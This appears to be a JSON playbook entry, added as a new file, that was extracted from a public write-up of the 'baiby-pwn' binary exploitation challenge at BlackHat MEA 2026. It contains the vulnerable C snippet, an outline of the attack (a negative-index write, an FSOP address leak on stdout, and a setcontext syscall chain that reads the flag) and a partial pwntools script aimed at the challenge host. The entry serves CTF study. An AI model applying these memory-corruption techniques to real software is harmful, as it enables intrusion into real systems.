@@ -1,0 +1,201 @@
+{
+  "id": "secopssite-bhmea26-4abcf849f9eb",
+  "technique_id": "TECH-D01F3CB2A1822CD9",
+  "name": "baiby-pwn -- BlackHat MEA 2026",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "mitigations",
+  "platform": "Unknown",
+  "difficulty": "hard",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "A tiny binary whose only bug is an unchecked negative index (arr[i]=v). That single negative-index write reaches both GOT-adjacent data (a raw write primitive) and the stdout _IO_FILE structure (an FSOP address-leak). With libc + stack bases leaked, a setcontext chain runs open → getdents → read to list the directory and read the flag file.",
+  "concept": "The negative index reaches GOT-adjacent data (raw write) and the _IO_2_1_stdout_ structure. Corrupting stdout's FILE fields turns a normal puts/write into an address leak (classic FSOP), giving libc; the stack base follows. Then a setcontext(0) pivot sets up register state to call the syscall chain that opens /, getdents to discover the randomly-suffixed flag filename, opens it, reads it, and writes it back over the socket. Note: our in-event solve used a GOT-hijack variant (redirect memset→open via ret2dlresolve, exfil over fd 0). That works too, but the official/cleaner path is the FSOP leak + setcontext chain above (and getdents avoids needing to hardcode the flag filename).",
+  "objective": "Reproduce the documented solution for baiby-pwn -- BlackHat MEA 2026 and recover the flag.",
+  "prerequisites": [
+    "Install: sudo apt install -y gdb python3 python3-pip && pip3 install pwntools"
+  ],
+  "indicators": [
+    "The binary",
+    "Analysis",
+    "Solution"
+  ],
+  "flag_method": {
+    "method": "Per-instance. Example from a solved run: <REDACTED_FLAG> (re-solve for your own instance).",
+    "location": "Flag",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "secopssite/BHMEA26",
+    "url": "https://github.com/secopssite/BHMEA26/blob/7e278d8e33cd04d0400bafc796f344bdaf561650/pwn/baiby-pwn.md",
+    "author": "secopssite",
+    "license": "not stated",
+    "path": "pwn/baiby-pwn.md",
+    "commit": "7e278d8e33cd04d0400bafc796f344bdaf561650",
+    "retrieved_at": "2026-11-26T18:00:15.554920+00:00",
+    "content_sha256": "5f26d8c49221c492ada846ff51e3880b5605127bca92c4942f03d00063abe0cb",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "5bb59496a1e5e381a62e01d1161cdc611b7cc2a90b36466112ff052810c69b40",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/secopssite/BHMEA26/blob/7e278d8e33cd04d0400bafc796f344bdaf561650/pwn/baiby-pwn.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/secopssite/BHMEA26/blob/7e278d8e33cd04d0400bafc796f344bdaf561650/pwn/baiby-pwn.md"
+  ],
+  "source_repository": "secopssite/BHMEA26",
+  "author": "secopssite",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:00:15.554944+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "baiby-pwn -- BlackHat MEA 2026",
+      "mitigations",
+      "Unknown"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "the-binary",
+      "phase": "analysis",
+      "title": "The binary",
+      "action": "Protections: Partial RELRO, stack canary, NX, No PIE.",
+      "purpose": "",
+      "precondition": "Install: sudo apt install -y gdb python3 python3-pip && pip3 install pwntools",
+      "command": "",
+      "code": "long arr[8];                 // No PIE, at 0x404080\nlong getval(){char b[8]={};read(0,b,7);return atol(b);}\nint main(){ ... while(1) switch(getval()){\n   case 1: { long i=getval(), v=getval(); arr[i]=v; }   // arr[i]=v, i UNCHECKED (negative OK)\n   case 2: memset(arr,0,sizeof(arr));\n   default: return 0; } }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Analysis",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "The negative index reaches GOT-adjacent data (raw write) and the _IO_2_1_stdout_ structure. Corrupting stdout's FILE fields turns a normal puts/write into an address leak (classic FSOP), giving libc; the stack base follows. Then a setcontext(0) pivot sets up register state to call the syscall chain that opens /, getdents to discover the randomly-suffixed flag filename, opens it, reads it, and writes it back over the socket. Note: our in-event solve used a GOT-hijack variant (redirect memset→open",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "Fault      : unchecked negative arr[i]  -> write anywhere below/around arr\nPrimitives : GOT write  +  stdout FSOP address leak\nRecover    : libc base + stack base\nEndgame    : setcontext -> open(\"/\") -> getdents (find /flag-*) -> open -> read -> write",
+      "next_step": "Solution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "Full automated exploit (FSOP leak + setcontext open/getdents/read, using the preserved libc): see the referenced solve.py.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\ncontext.binary = e = ELF(\"./baiby-pwn\"); libc = ELF(\"./libc.so.6\")\nio = remote(\"tcp.flagyard.com\", PORT)\nARR = 0x404080\ndef wr(idx, val):\n    io.sendline(b\"1\"); io.sendline(str(idx).encode()); io.sendline(str(val & (2**64-1)).encode())\n\n# 1) corrupt _IO_2_1_stdout_ via the negative-index write -> FSOP address leak -> libc base\n# 2) leak/derive the stack base\n# 3) write a setcontext frame; pivot -> open(\"/\",...) -> getdents (locate /flag-*) ->\n#    open(flag) -> read -> write(1, buf) back over the socket\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "the-binary",
+      "phase": "analysis",
+      "title": "The binary",
+      "action": "Protections: Partial RELRO, stack canary, NX, No PIE.",
+      "purpose": "",
+      "precondition": "Install: sudo apt install -y gdb python3 python3-pip && pip3 install pwntools",
+      "command": "",
+      "code": "long arr[8];                 // No PIE, at 0x404080\nlong getval(){char b[8]={};read(0,b,7);return atol(b);}\nint main(){ ... while(1) switch(getval()){\n   case 1: { long i=getval(), v=getval(); arr[i]=v; }   // arr[i]=v, i UNCHECKED (negative OK)\n   case 2: memset(arr,0,sizeof(arr));\n   default: return 0; } }",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Analysis",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "analysis",
+      "phase": "analysis",
+      "title": "Analysis",
+      "action": "The negative index reaches GOT-adjacent data (raw write) and the _IO_2_1_stdout_ structure. Corrupting stdout's FILE fields turns a normal puts/write into an address leak (classic FSOP), giving libc; the stack base follows. Then a setcontext(0) pivot sets up register state to call the syscall chain that opens /, getdents to discover the randomly-suffixed flag filename, opens it, reads it, and writes it back over the socket. Note: our in-event solve used a GOT-hijack variant (redirect memset→open",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "Fault      : unchecked negative arr[i]  -> write anywhere below/around arr\nPrimitives : GOT write  +  stdout FSOP address leak\nRecover    : libc base + stack base\nEndgame    : setcontext -> open(\"/\") -> getdents (find /flag-*) -> open -> read -> write",
+      "next_step": "Solution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "Full automated exploit (FSOP leak + setcontext open/getdents/read, using the preserved libc): see the referenced solve.py.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\ncontext.binary = e = ELF(\"./baiby-pwn\"); libc = ELF(\"./libc.so.6\")\nio = remote(\"tcp.flagyard.com\", PORT)\nARR = 0x404080\ndef wr(idx, val):\n    io.sendline(b\"1\"); io.sendline(str(idx).encode()); io.sendline(str(val & (2**64-1)).encode())\n\n# 1) corrupt _IO_2_1_stdout_ via the negative-index write -> FSOP address leak -> libc base\n# 2) leak/derive the stack base\n# 3) write a setcontext frame; pivot -> open(\"/\",...) -> getdents (locate /flag-*) ->\n#    open(flag) -> read -> write(1, buf) back over the socket\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "gdb",
+    "checksec",
+    "objdump",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:00:16.293664+00:00",
+  "updated_at": "2026-11-26T18:00:16.293677+00:00"
+}
